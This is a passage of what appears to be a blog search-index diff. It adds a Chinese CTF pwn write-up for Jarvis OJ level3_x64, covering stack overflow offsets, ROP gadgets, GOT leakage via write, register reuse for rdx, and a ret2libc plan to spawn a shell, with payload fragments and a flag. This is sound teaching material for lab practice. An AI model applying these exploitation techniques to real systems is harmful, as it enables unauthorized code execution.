@@ -23437,4 +23437,1874 @@
         <tag>LFI</tag>
       </tags>
   </entry>
+  <entry>
+    <title>Pwn 入门：Jarvis OJ level3_x64——没有 pop rdx，借 read 留下的 0x200 泄露整张 GOT 表</title>
+    <url>//2026/11/29/pwn-ctf-jarvisoj-level3-x64/</url>
+    <content><![CDATA[<div class="note primary flat"><p><strong>一分钟速览</strong></p>
+<ul>
+<li><strong>难度</strong>：入门（做完 <a href="/2026/11/18/pwn-ctf-jarvisoj-level2-x64/">Jarvis OJ level2_x64</a> 之后，正好练“参数寄存器凑不齐”的 ret2libc）</li>
+<li><strong>考点</strong>：64 位 ROP、ret2libc、GOT 泄露、write 的三参数调用、复用寄存器、栈对齐、LibcSearcher 多条件查库</li>
+<li><strong>保护</strong>：No RELRO、No Canary、NX enabled、No PIE、not stripped</li>
+<li><strong>漏洞</strong>：<code>vulnerable_function</code> 里 <code>buf[128]</code>，却 <code>read(0, buf, 0x200)</code></li>
+<li><strong>偏移</strong>：<code>0x80 + 8 = 136</code> 字节到返回地址</li>
+<li><strong>关键地址</strong>：<code>vulnerable_function = 0x4005e6</code>、<code>pop rdi; ret = 0x4006b3</code>、<code>pop rsi; pop r15; ret = 0x4006b1</code>、<code>ret = 0x400499</code></li>
+<li><strong>关键 GOT</strong>：<code>write@got = 0x600a58</code>、<code>read@got = 0x600a60</code>、<code>__libc_start_main@got = 0x600a68</code></li>
+<li><strong>利用链</strong>：第一段 <code>write(1, write_got, 0x200)</code> 泄露 → 回 <code>vulnerable_function</code>；第二段 <code>ret; pop rdi; /bin/sh; system</code></li>
+<li><strong>难点</strong>：程序里没有 <code>pop rdx</code>；借 <code>read</code> 之前设好的 <code>rdx = 0x200</code>；泄露前必须确认 GOT 已被解析</li>
+<li><strong>结果</strong>：<code>system(&quot;/bin/sh&quot;)</code> 拿到 shell，<code>cat /flag</code></li>
+<li><strong>flag</strong>：<code>CTF2{7d94ad7a-fece-43d1-8c21-15cecd0a2e8f}</code></li>
+<li><strong>思考题</strong>：文中有 10 道，答案默认折叠，建议先自己想一遍</li>
+</ul>
+</div>
+
+<div class="note info flat"><p><strong>阅读说明</strong></p>
+<ul>
+<li><strong>前置知识</strong>：栈溢出、64 位调用约定（<code>rdi / rsi / rdx</code>）、GOT&#x2F;PLT、ROP、pwntools。如果还没做过 64 位 ret2plt，先看 <a href="/2026/11/18/pwn-ctf-jarvisoj-level2-x64/">Jarvis OJ level2_x64</a>；ret2libc 的“泄露 → 算基址 → 二段打”如果还比较模糊，可以看 <a href="/2026/11/23/pwn-ctf-hgame2022-enter-the-pwn-land/#%E5%85%88%E6%89%BE-system%EF%BC%9F%E6%89%BE%E4%BA%86%E4%B8%80%E5%9C%88%EF%BC%8C%E6%B2%A1%E6%9C%89">HGAME 2022 enter the pwn land</a> 里对应的部分。</li>
+<li><strong>工具</strong>：<code>file</code>、<code>checksec</code>、IDA、ROPgadget、<code>readelf</code>、gdb + pwndbg、pwntools、<code>LibcSearcher</code></li>
+<li><strong>环境</strong>：Linux（Kali &#x2F; Ubuntu）。文中的靶场地址是当时的临时环境，现在多半已经失效，请换成自己的靶场或本地环境</li>
+<li><strong>这里用到的“借寄存器”技巧</strong>：依赖 glibc <code>read</code> 的实现细节，不是 ABI 保证。换 libc、换题时要重新确认</li>
+<li><strong>知识点索引</strong>：每个章节标题下面的 <code>01 · 程序信息收集 · Lv.1</code> 小标签，对应页面上方“做题指引”星图里的浮动小球。点小球会跳到对应章节并高亮</li>
+<li>本文所有操作仅用于<strong>授权靶场和本地环境</strong>，请勿对未授权的目标做任何测试</li>
+</ul>
+</div>
+
+<div class="note default flat"><p><strong>做题路线</strong></p>
+<p><code>file / checksec</code> → <code>IDA 看 main 和 vulnerable_function</code> → <code>数偏移 128 + 8</code> → <code>找 pop rdi / pop rsi / pop rdx</code> → <code>发现没有 pop rdx</code> → <code>回头看 read 之前的 mov edx, 0x200</code> → <code>第一段 write(1, write_got, 0x200)</code> → <code>LibcSearcher 反查 libc</code> → <code>第二段 ret; pop rdi; /bin/sh; system</code> → <code>拿 shell 读 flag</code></p>
+</div>
+
+<h2 id="先把程序看明白"><a href="#先把程序看明白" class="headerlink" title="先把程序看明白"></a>先把程序看明白</h2><p class="kp-index"><span class="kp-index__no">01</span><span class="kp-index__name">程序信息收集</span><span class="kp-index__lv">Lv.1</span></p>
+
+<p>依旧公式起手：先 <code>file</code> + <code>checksec</code>，再 IDA 看源码，最后 gdb 跟一遍反汇编。这道题是经典的 ret2libc，但比上一道 <a href="/2026/11/18/pwn-ctf-jarvisoj-level2-x64/">Jarvis OJ level2_x64</a> 多了一层：程序里既没有现成的 <code>system@plt</code>，也找不到 <code>pop rdx</code>。</p>
+<p>先看 <code>main</code>：</p>
+<p><img src="/2026/11/29/pwn-ctf-jarvisoj-level3-x64/01-main.png" alt="IDA 里的 main"></p>
+<p><em>图 1：main 先调 <code>vulnerable_function()</code>，再 <code>write(1, &quot;Hello, World!\n&quot;, 0xE)</code></em></p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="type">int</span> __fastcall <span class="title function_">main</span><span class="params">(<span class="type">int</span> argc, <span class="type">const</span> <span class="type">char</span> **argv, <span class="type">const</span> <span class="type">char</span> **envp)</span></span><br><span class="line">&#123;</span><br><span class="line">  vulnerable_function();</span><br><span class="line">  <span class="keyword">return</span> write(<span class="number">1</span>, <span class="string">&quot;Hello, World!\n&quot;</span>, <span class="number">0xEu</span>LL);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p><code>main</code> 只做两件事：先调 <code>vulnerable_function()</code>，再打印一句 Hello World。所以真正的输入和溢出都在 <code>vulnerable_function</code> 里。</p>
+<p>先确认保护：</p>
+<p><img src="/2026/11/29/pwn-ctf-jarvisoj-level3-x64/02-checksec.png" alt="file 和 checksec"></p>
+<p><em>图 2：64 位 ELF、动态链接、not stripped；No RELRO &#x2F; No Canary &#x2F; NX &#x2F; No PIE</em></p>
+<p>逐条看：</p>
+<table>
+<thead>
+<tr>
+<th>检查项</th>
+<th>结果</th>
+<th>对利用的影响</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>架构</td>
+<td><code>amd64</code></td>
+<td>参数走寄存器：<code>rdi</code>、<code>rsi</code>、<code>rdx</code></td>
+</tr>
+<tr>
+<td>RELRO</td>
+<td>No RELRO</td>
+<td>GOT 可写，但本题不需要改 GOT</td>
+</tr>
+<tr>
+<td>Canary</td>
+<td>No canary found</td>
+<td>可以直接覆盖返回地址，不用先泄露 Canary</td>
+</tr>
+<tr>
+<td>NX</td>
+<td>enabled</td>
+<td>栈不可执行，不能直接往栈上放 shellcode</td>
+</tr>
+<tr>
+<td>PIE</td>
+<td>No PIE (<code>0x400000</code>)</td>
+<td>代码段和 GOT 的地址固定，可以写死</td>
+</tr>
+<tr>
+<td>Stripped</td>
+<td>No</td>
+<td>函数名还在，IDA 看着舒服</td>
+</tr>
+</tbody></table>
+<p>再看漏洞函数：</p>
+<p><img src="/2026/11/29/pwn-ctf-jarvisoj-level3-x64/03-vuln-source.png" alt="IDA 里的 vulnerable_function"></p>
+<p><em>图 3：<code>buf[128]</code>，<code>read</code> 却读 <code>0x200</code> 字节</em></p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="type">ssize_t</span> <span class="title function_">vulnerable_function</span><span class="params">()</span></span><br><span class="line">&#123;</span><br><span class="line">  _BYTE buf[<span class="number">128</span>]; <span class="comment">// [rsp+0h] [rbp-80h] BYREF</span></span><br><span class="line"></span><br><span class="line">  write(<span class="number">1</span>, <span class="string">&quot;Input:\n&quot;</span>, <span class="number">7uLL</span>);</span><br><span class="line">  <span class="keyword">return</span> read(<span class="number">0</span>, buf, <span class="number">0x200u</span>LL);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>两个关键信息：</p>
+<ol>
+<li><code>buf</code> 只有 <code>128</code> 字节，<code>read</code> 却允许读 <code>0x200</code> 字节，<strong>溢出 384 字节</strong>；</li>
+<li><code>read</code> 之前先 <code>write(1, &quot;Input:\n&quot;, 7)</code>，说明 <code>write@plt</code> 在这之前已经被调用过一次，GOT 里大概率已经填好了真实地址。</li>
+</ol>
+<p><code>main</code> 的反汇编也印证了这一点：</p>
+<p><img src="/2026/11/29/pwn-ctf-jarvisoj-level3-x64/04-main-asm.png" alt="main 的反汇编"></p>
+<p><em>图 4：<code>call vulnerable_function</code> 之后才是 <code>mov edx, 0xE; mov esi, &quot;Hello...&quot;; mov edi, 1; call write@plt</code></em></p>
+<p>注意 <code>main</code> 里的 <code>write</code> 是在 <code>vulnerable_function</code> 返回之后才执行的。真正先把 <code>write</code> 的 GOT 槽填好的，是 <code>vulnerable_function</code> 自己那句 <code>write(1, &quot;Input:\n&quot;, 7)</code>。</p>
+<p><code>vulnerable_function</code> 的反汇编：</p>
+<p><img src="/2026/11/29/pwn-ctf-jarvisoj-level3-x64/05-vuln-asm.png" alt="vulnerable_function 的反汇编"></p>
+<p><em>图 5：<code>add rsp, 0xFFFFFFFFFFFFFF80</code> 就是 <code>sub rsp, 0x80</code>；<code>buf</code> 在 <code>rbp-0x80</code>；<code>read</code> 的第三个参数是 <code>0x200</code></em></p>
+<p>重点先记下来，后面会反复用到：</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">0x4005f3 &lt;+13&gt;:  mov    edx, 0x7</span><br><span class="line">0x4005f8 &lt;+18&gt;:  mov    esi, 0x4006d4</span><br><span class="line">0x4005fd &lt;+23&gt;:  mov    edi, 0x1</span><br><span class="line">0x4005fd        call   write@plt          ; write(1, &quot;Input:\n&quot;, 7)</span><br><span class="line">0x400602 &lt;+28&gt;:  lea    rax, [rbp-0x80]    ; rax = buf</span><br><span class="line">0x400606 &lt;+32&gt;:  mov    edx, 0x200         ; 第三个参数 = 0x200</span><br><span class="line">0x40060b &lt;+37&gt;:  mov    rsi, rax           ; 第二个参数 = buf</span><br><span class="line">0x40060e &lt;+40&gt;:  mov    edi, 0x0           ; 第一个参数 = 0</span><br><span class="line">0x400613 &lt;+45&gt;:  call   read@plt           ; read(0, buf, 0x200)</span><br><span class="line">0x400618 &lt;+50&gt;:  leave</span><br><span class="line">0x400619 &lt;+51&gt;:  ret</span><br></pre></td></tr></table></figure>
+
+<p>最后看一眼函数列表：</p>
+<p><img src="/2026/11/29/pwn-ctf-jarvisoj-level3-x64/06-functions.png" alt="函数列表"></p>
+<p><em>图 6：能看到 <code>write</code>、<code>read</code>、<code>__libc_start_main</code>、<code>vulnerable_function</code>、<code>main</code>，但没有 <code>system</code>，也没有后门</em></p>
+<p>三个结论：</p>
+<ul>
+<li>程序里<strong>没有</strong> <code>system</code> 和现成的 <code>/bin/sh</code>，ret2text &#x2F; ret2plt 直接打的思路走不通；</li>
+<li>有栈溢出，且 No PIE、No Canary，可以放心写 ROP；</li>
+<li>程序是动态链接的，<code>system</code> 在 libc 里。<strong>只要泄露一个 libc 函数的地址，就能算出整个 libc 的基址。</strong></li>
+</ul>
+<p>这就是 ret2libc。</p>
+<details class="note nx-note think">
+<summary><p><strong>思考 01｜这题为什么不能像 level2_x64 那样，直接 <code>pop rdi; /bin/sh; system@plt</code>？</strong></p>
+</summary>
+<div class="nx-note__body"><p>因为 level2_x64 的程序自己导入了 <code>system</code>，还有现成的 <code>/bin/sh</code> 字符串，<code>system@plt</code> 就是一块固定的跳板代码。</p>
+<p>这题的程序里没有 <code>system</code>，也没有 <code>/bin/sh</code>。libc 里有，但 libc 的加载地址受 ASLR 影响，每次运行都可能不同。所以不能写死，必须先泄露一个 libc 函数的真实地址，算出 <code>libc_base</code>，再算出 <code>system</code> 和 <code>/bin/sh</code> 的地址。</p>
+<p>一句话：<strong>level2_x64 打的是程序自己的 PLT，level3_x64 打的是 libc 里的符号。</strong></p>
+</div>
+</details>
+
+<h2 id="溢出点与偏移"><a href="#溢出点与偏移" class="headerlink" title="溢出点与偏移"></a>溢出点与偏移</h2><p class="kp-index"><span class="kp-index__no">02</span><span class="kp-index__name">栈溢出偏移</span><span class="kp-index__lv">Lv.2</span></p>
+
+<p><code>buf</code> 在 <code>rbp-0x80</code>，<code>0x80</code> 就是 128。栈大概长这样：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">高地址</span><br><span class="line">+--------------------------+  &lt;- rbp + 0x8</span><br><span class="line">| 返回地址（8 字节）        |  &lt;- 偏移 0x88</span><br><span class="line">+--------------------------+  &lt;- rbp</span><br><span class="line">| 保存的 rbp（8 字节）      |  &lt;- 偏移 0x80</span><br><span class="line">+--------------------------+  &lt;- rbp - 0x80</span><br><span class="line">| buf[128]                 |  &lt;- 偏移 0x00</span><br><span class="line">| ...                      |</span><br><span class="line">+--------------------------+  &lt;- rsp</span><br><span class="line">低地址</span><br></pre></td></tr></table></figure>
+
+<p>所以：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">buf[128]              : 偏移 0x00 ~ 0x7f   （128 字节）</span><br><span class="line">保存的 rbp            : 偏移 0x80 ~ 0x87   （8 字节）</span><br><span class="line">返回地址              : 偏移 0x88 开始</span><br></pre></td></tr></table></figure>
+
+<p>填充长度就是：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">PADDING = <span class="number">128</span> + <span class="number">8</span>   <span class="comment"># 0x80 + 8 = 0x88 = 136</span></span><br></pre></td></tr></table></figure>
+
+<p><code>read</code> 允许读 <code>0x200</code> 字节，第一段链子是 <code>8</code> 个 8 字节槽位，总共 <code>136 + 64 = 200</code> 字节，完全放得下。</p>
+<details class="note nx-note think">
+<summary><p><strong>思考 02｜为什么偏移是 <code>128 + 8</code>，而不是只填 128 字节？</strong></p>
+</summary>
+<div class="nx-note__body"><p><code>buf</code> 结束的位置是保存的 <code>rbp</code>，不是返回地址。</p>
+<ul>
+<li><code>buf</code> 占 <code>0x00 ~ 0x7f</code>；</li>
+<li>紧接着 <code>0x80 ~ 0x87</code> 是保存的 <code>rbp</code>；</li>
+<li>返回地址从 <code>0x88</code> 开始。</li>
+</ul>
+<p>只填 128 字节，刚好把 <code>buf</code> 写满，返回地址一个字节都没碰到。必须再越过 8 字节的 saved rbp，才能覆盖返回地址。这就是 <code>128 + 8</code> 的来历。</p>
+</div>
+</details>
+
+<h2 id="找-gadget：三个参数，只找到两个"><a href="#找-gadget：三个参数，只找到两个" class="headerlink" title="找 gadget：三个参数，只找到两个"></a>找 gadget：三个参数，只找到两个</h2><p class="kp-index"><span class="kp-index__no">03</span><span class="kp-index__name">pop rdi 传参</span><span class="kp-index__lv">Lv.3</span></p>
+
+<p>我们要打的是 <code>write</code>，它的原型是：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="type">ssize_t</span> <span class="title function_">write</span><span class="params">(<span class="type">int</span> fd, <span class="type">const</span> <span class="type">void</span> *buf, <span class="type">size_t</span> count)</span>;</span><br></pre></td></tr></table></figure>
+
+<p>64 位下三个参数分别走 <code>rdi</code>、<code>rsi</code>、<code>rdx</code>：</p>
+<table>
+<thead>
+<tr>
+<th>参数</th>
+<th>寄存器</th>
+<th>我们想传的值</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>fd</code></td>
+<td><code>rdi</code></td>
+<td><code>1</code>（stdout）</td>
+</tr>
+<tr>
+<td><code>buf</code></td>
+<td><code>rsi</code></td>
+<td><code>write_got</code>（要泄露的 GOT 槽地址）</td>
+</tr>
+<tr>
+<td><code>count</code></td>
+<td><code>rdx</code></td>
+<td>想写多少字节</td>
+</tr>
+</tbody></table>
+<p>所以要找三个 gadget。先找 <code>pop rdi</code>：</p>
+<p><img src="/2026/11/29/pwn-ctf-jarvisoj-level3-x64/07-pop-rdi.png" alt="pop rdi"></p>
+<p><em>图 7：<code>0x4006b3 : pop rdi ; ret</code></em></p>
+<p>再找 <code>pop rsi</code>：</p>
+<p><img src="/2026/11/29/pwn-ctf-jarvisoj-level3-x64/08-pop-rsi.png" alt="pop rsi"></p>
+<p><em>图 8：<code>0x4006b1 : pop rsi ; pop r15 ; ret</code></em></p>
+<p>这个 gadget 后面多了一个 <code>pop r15</code>。没关系，<code>r15</code> 我们不用，但<strong>链子里必须给它留一个 8 字节的位置</strong>，否则它会吃掉下一个 gadget 的地址。</p>
+<p>继续找 <code>pop rdx</code>：</p>
+<p><img src="/2026/11/29/pwn-ctf-jarvisoj-level3-x64/09-pop-rdx.png" alt="找不到 pop rdx"></p>
+<p><em>图 9：<code>grep &#39;pop rdx&#39;</code> 没有任何输出</em></p>
+<p>试试 <code>pop edx</code>：</p>
+<p><img src="/2026/11/29/pwn-ctf-jarvisoj-level3-x64/10-pop-edx.png" alt="找不到 pop edx"></p>
+<p><em>图 10：<code>grep &#39;pop edx&#39;</code> 也没有</em></p>
+<p>那看看能不能用 <code>mov</code> 之类的指令间接控制 <code>rdx</code>：</p>
+<p><img src="/2026/11/29/pwn-ctf-jarvisoj-level3-x64/11-mov-gadgets.png" alt="mov gadget"></p>
+<p><em>图 11：只有 <code>mov edi, 0x600a88</code>、<code>mov byte ptr [rip+...], 1</code> 这类，没有能把我们控制的值搬进 <code>rdx</code> 的 gadget</em></p>
+<p>到这里，常规思路就卡住了：<strong>三个参数，只凑齐两个。</strong></p>
+<details class="note nx-note think">
+<summary><p><strong>思考 03｜<code>pop rsi; pop r15; ret</code> 里的 <code>r15</code> 到底填什么？为什么不能省略？</strong></p>
+</summary>
+<div class="nx-note__body"><p>填什么都行，<code>0</code>、<code>&#39;A&#39; * 8</code>、<code>0xdeadbeef</code> 都可以——<code>write</code> 不读 <code>r15</code>，它只是被 <code>pop</code> 弹进寄存器而已。</p>
+<p>但<strong>不能省略</strong>。这个 gadget 的语义是：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">pop rsi   ← 栈顶第 1 个 qword</span><br><span class="line">pop r15   ← 栈顶第 2 个 qword</span><br><span class="line">ret       ← 栈顶第 3 个 qword</span><br></pre></td></tr></table></figure>
+
+<p>它一次消费三个 8 字节槽位。如果你只给了 <code>rsi</code> 的值和下一个 gadget，下一个 gadget 的地址就会被 <code>pop r15</code> 吃掉，<code>ret</code> 接着跳到后面的参数上，整条链直接错位。</p>
+<p>所以链子里必须写成：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">p64(pop_rsi_r15_ret) + p64(write_got) + p64(<span class="number">0</span>) + p64(write_plt)</span><br><span class="line"><span class="comment">#                        ↑ rsi          ↑ r15      ↑ ret 的目标</span></span><br></pre></td></tr></table></figure></div>
+</details>
+
+<h2 id="没有-pop-rdx，就借-read-留下的-rdx"><a href="#没有-pop-rdx，就借-read-留下的-rdx" class="headerlink" title="没有 pop rdx，就借 read 留下的 rdx"></a>没有 pop rdx，就借 read 留下的 rdx</h2><p class="kp-index"><span class="kp-index__no">04</span><span class="kp-index__name">复用寄存器传参</span><span class="kp-index__lv">Lv.4</span></p>
+
+<p>先别急着找别的 gadget。回头看 <code>vulnerable_function</code> 的反汇编，图 5 里有一行很关键：</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">0x400606 &lt;+32&gt;:  mov    edx, 0x200</span><br><span class="line">0x40060b &lt;+37&gt;:  mov    rsi, rax</span><br><span class="line">0x40060e &lt;+40&gt;:  mov    edi, 0x0</span><br><span class="line">0x400613 &lt;+45&gt;:  call   read@plt</span><br><span class="line">0x400618 &lt;+50&gt;:  leave</span><br><span class="line">0x400619 &lt;+51&gt;:  ret</span><br></pre></td></tr></table></figure>
+
+<p><code>read</code> 的第三个参数就是 <code>rdx = 0x200</code>。<code>read</code> 返回之后，程序紧接着 <code>leave; ret</code>，<strong>中间没有任何指令去改 <code>rdx</code></strong>。</p>
+<p>也就是说，等我们劫持到返回地址、开始执行 ROP 链的时候，<code>rdx</code> 里还留着 <code>0x200</code>。</p>
+<p>再检查我们的链子：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">ret                  → 只动 rsp</span><br><span class="line">pop rdi; ret         → 只动 rdi</span><br><span class="line">pop rsi; pop r15; ret → 只动 rsi、r15</span><br></pre></td></tr></table></figure>
+
+<p>没有一条指令碰 <code>rdx</code>。所以 <code>ret</code> 到 <code>write@plt</code> 的那一刻，三个参数天然就齐了：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">rdi = 1          ← pop rdi 设置</span><br><span class="line">rsi = write_got  ← pop rsi 设置</span><br><span class="line">rdx = 0x200      ← read 之前留下的，没人动</span><br></pre></td></tr></table></figure>
+
+<p><strong>这就是这道题的核心：找不到 <code>pop rdx</code>，就借程序自己设好的 <code>rdx</code>。</strong></p>
+<p>为什么 <code>read</code> 之后 <code>rdx</code> 还在？拆开看：</p>
+<ol>
+<li><code>read</code> 的返回值放在 <code>rax</code>，不是 <code>rdx</code>；</li>
+<li>glibc 的 <code>read</code> 本质上是一个系统调用包装，<code>syscall</code> 指令只破坏 <code>rcx</code> 和 <code>r11</code>，<code>rdx</code> 作为入参原样保留；</li>
+<li>第一次走 PLT 解析时，<code>_dl_runtime_resolve</code> 会保存并恢复包括 <code>rdx</code> 在内的参数寄存器，所以即使是第一次调用，<code>rdx</code> 也不会丢；</li>
+<li>我们的 gadget 都不碰 <code>rdx</code>。</li>
+</ol>
+<div class="note warning flat"><p><strong>这是实现细节，不是 ABI 保证。</strong></p>
+<p>按 SysV 调用约定，<code>rdx</code> 是 caller-saved，函数返回后调用者不能假设它还是原值。这题能这么打，是因为 glibc 的 <code>read</code> 恰好没改 <code>rdx</code>。换 libc 版本、换函数、换题目时，最好在 gdb 里确认一下：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">b *0x400619        # read 返回后的 ret</span><br><span class="line">c</span><br><span class="line">p/x $rdx           # 看是不是 0x200</span><br></pre></td></tr></table></figure></div>
+
+<details class="note nx-note think">
+<summary><p><strong>思考 04｜既然 <code>read</code> 的返回值在 <code>rax</code>，为什么不能把 <code>rax</code> 挪到 <code>rdx</code> 当长度？</strong></p>
+</summary>
+<div class="nx-note__body"><p>两个原因。</p>
+<p>第一，程序里没有 <code>mov rdx, rax; ret</code> 这样的 gadget。前面 <code>grep &#39;mov &#39;</code> 翻过，能用的 <code>mov</code> 都不是往 <code>rdx</code> 写的。</p>
+<p>第二，就算有，<strong><code>rax</code> 的值也不一定是 <code>0x200</code></strong>。<code>read</code> 返回的是“实际读到了多少字节”。第一段 payload 是 <code>136</code> 字节填充加 8 个槽位，一共 <code>200</code> 字节，<code>sendline</code> 再加一个换行，实际发出去 <code>201</code> 字节（<code>0xc9</code>）；<code>read</code> 读到这些就返回了，<code>rax</code> 会是 <code>0xc9</code>，不是 <code>0x200</code>。（图 14 里的 <code>Sent 0xa9 bytes</code> 是第二段 payload 的长度：<code>136 + 4 × 8 + 1 = 169</code>。）</p>
+<p>而 <code>rdx</code> 保存的是<strong>请求长度</strong> <code>0x200</code>，不管实际读到多少，它都不变。所以这里用 <code>rdx</code> 比用 <code>rax</code> 更合适：我们要的是“尽量多写一点”，不是“写实际读到的那么多”。</p>
+</div>
+</details>
+
+<h2 id="GOT-表里到底有什么"><a href="#GOT-表里到底有什么" class="headerlink" title="GOT 表里到底有什么"></a>GOT 表里到底有什么</h2><p class="kp-index"><span class="kp-index__no">05</span><span class="kp-index__name">ret2plt</span><span class="kp-index__lv">Lv.3</span></p>
+
+<p>要泄露 libc 地址，先得搞清楚 GOT 里存的是什么。</p>
+<p>回忆一下 GOT&#x2F;PLT：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">call write@plt</span><br><span class="line">  → jmp [write@got]</span><br><span class="line">     ├─ 第一次：跳到动态解析器，解析出 libc 里的 write，把真实地址写回 GOT</span><br><span class="line">     └─ 之后：GOT 里就是 libc write 的真实地址，直接跳</span><br></pre></td></tr></table></figure>
+
+<p>这里有一个非常重要的细节：<strong>在函数第一次被调用之前，GOT 槽里存的不是 libc 地址</strong>，而是指回 PLT 的一段解析桩代码（通常是 <code>plt + 6</code>，比如 <code>write@plt = 0x4004b0</code>，对应的桩就是 <code>0x4004b6</code>）。只有第一次调用完成之后，槽里才会被写成 libc 的真实地址。</p>
+<p>看看这个程序导入了哪些函数：</p>
+<p><img src="/2026/11/29/pwn-ctf-jarvisoj-level3-x64/12-dynsym.png" alt=".dynsym"></p>
+<p><em>图 12：<code>.dynsym</code> 里只有 <code>write</code>、<code>read</code>、<code>__libc_start_main</code>、<code>__gmon_start__</code> 这几个导入符号</em></p>
+<p>再看重定位表：</p>
+<p><img src="/2026/11/29/pwn-ctf-jarvisoj-level3-x64/13-relocations.png" alt=".rela.plt"></p>
+<p><em>图 13：<code>.rela.plt</code> 里 4 个条目，偏移分别是 <code>0x600a58</code>（write）、<code>0x600a60</code>（read）、<code>0x600a68</code>（<code>__libc_start_main</code>）、<code>0x600a70</code>（<code>__gmon_start__</code>）</em></p>
+<p><code>.got.plt</code> 的槽位顺序由 <code>.rela.plt</code> 的排列决定，链接器按表里的顺序分配。前三个槽位是保留的：</p>
+<table>
+<thead>
+<tr>
+<th>地址</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>0x600a40</code></td>
+<td>GOT[0]：<code>.dynamic</code> 的地址</td>
+</tr>
+<tr>
+<td><code>0x600a48</code></td>
+<td>GOT[1]：<code>link_map</code></td>
+</tr>
+<tr>
+<td><code>0x600a50</code></td>
+<td>GOT[2]：解析器入口</td>
+</tr>
+<tr>
+<td><code>0x600a58</code></td>
+<td><code>write</code></td>
+</tr>
+<tr>
+<td><code>0x600a60</code></td>
+<td><code>read</code></td>
+</tr>
+<tr>
+<td><code>0x600a68</code></td>
+<td><code>__libc_start_main</code></td>
+</tr>
+<tr>
+<td><code>0x600a70</code></td>
+<td><code>__gmon_start__</code></td>
+</tr>
+</tbody></table>
+<p>所以 <code>write</code> 是第一个用户槽位，后面三个符号是<strong>连续</strong>的。这就是为什么从 <code>write_got</code> 开始 dump，一次能把三个地址都带出来。</p>
+<p>还有一个坑必须确认：<strong>泄露的函数必须已经被调用过</strong>，否则 GOT 里还是解析桩，不是 libc 地址。</p>
+<p>这题的条件刚好满足：</p>
+<ul>
+<li><code>write</code> 在 <code>vulnerable_function</code> 里打印 <code>Input:\n</code> 时被调用过（图 5 的 <code>call write@plt</code>）；</li>
+<li><code>read</code> 在溢出发生前刚刚被调用过（<code>call read@plt</code>）；</li>
+<li><code>__libc_start_main</code> 在进程启动时由 <code>_start</code> 调用过。</li>
+</ul>
+<p>三个槽都填好了，可以放心泄露。</p>
+<details class="note nx-note think">
+<summary><p><strong>思考 05｜为什么参数传 <code>write_got</code>，而不是 <code>write_plt</code>？</strong></p>
+</summary>
+<div class="nx-note__body"><p>因为 <code>write</code> 会把第二个参数当成<strong>内存地址</strong>，去读那个地址上的内容。</p>
+<ul>
+<li>传 <code>write_got = 0x600a58</code>：<code>write</code> 读到的是 GOT 槽里存的 libc 地址，打印出来就是我们想要的；</li>
+<li>传 <code>write_plt = 0x4004b0</code>：<code>write</code> 读到的是 PLT 跳板代码的机器码，打印出来是一堆 <code>ff 25 ...</code>，跟 libc 没关系。</li>
+</ul>
+<p>一句话：<strong>GOT 槽的地址是“仓库门牌号”，槽里的值才是“货”。我们传门牌号，让 <code>write</code> 自己去取货。</strong></p>
+</div>
+</details>
+
+<details class="note nx-note think">
+<summary><p><strong>思考 06｜如果泄露的函数从来没被调用过，GOT 里会是什么？</strong></p>
+</summary>
+<div class="nx-note__body"><p>是 PLT 的解析桩地址，形如 <code>0x4004b6</code>（<code>write@plt + 6</code>），不是 <code>0x7f...</code> 的 libc 地址。</p>
+<p>这时候你拿它去减 libc 偏移，算出来的 <code>libc_base</code> 完全是错的；或者 <code>LibcSearcher</code> 直接找不到候选。现象通常是：第一段能正常打印，第二段一打就崩。</p>
+<p>排查方法很简单：看一眼泄露出来的值。正常的 libc 地址是 <code>0x7f...</code> 开头；如果打印出来是 <code>0x400...</code>，说明这个槽还没解析，换一个已经调用过的函数，或者先想办法让它调用一次。</p>
+</div>
+</details>
+
+<h2 id="决定泄露-write，一次带走三个符号"><a href="#决定泄露-write，一次带走三个符号" class="headerlink" title="决定泄露 write，一次带走三个符号"></a>决定泄露 write，一次带走三个符号</h2><p class="kp-index"><span class="kp-index__no">06</span><span class="kp-index__name">libc 泄露</span><span class="kp-index__lv">Lv.4</span></p>
+
+<p>泄露的目标定成 <code>write</code>，理由有两个：</p>
+<ol>
+<li><code>write</code> 在 <code>.got.plt</code> 里排第一，从 <code>write_got</code> 开始 dump，后面的 <code>read</code>、<code>__libc_start_main</code> 自然一起出来；</li>
+<li>我们本来就要调用 <code>write</code> 来输出，<code>write@plt</code> 是现成的。</li>
+</ol>
+<p>第一段要构造的调用是：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">write(<span class="number">1</span>, write_got, <span class="number">0x200</span>);</span><br></pre></td></tr></table></figure>
+
+<p>它会把从 <code>write_got</code> 开始的 <code>0x200</code> 字节原样打到 stdout。按前面的槽位表，我们只关心前三段：</p>
+<table>
+<thead>
+<tr>
+<th>符号</th>
+<th>GOT 地址</th>
+<th>相对 <code>write_got</code> 的偏移</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>write</code></td>
+<td><code>0x600a58</code></td>
+<td><code>0x00</code></td>
+</tr>
+<tr>
+<td><code>read</code></td>
+<td><code>0x600a60</code></td>
+<td><code>0x08</code></td>
+</tr>
+<tr>
+<td><code>__libc_start_main</code></td>
+<td><code>0x600a68</code></td>
+<td><code>0x10</code></td>
+</tr>
+</tbody></table>
+<p>从收到的 <code>0x200</code> 字节里按偏移切出来就行：</p>
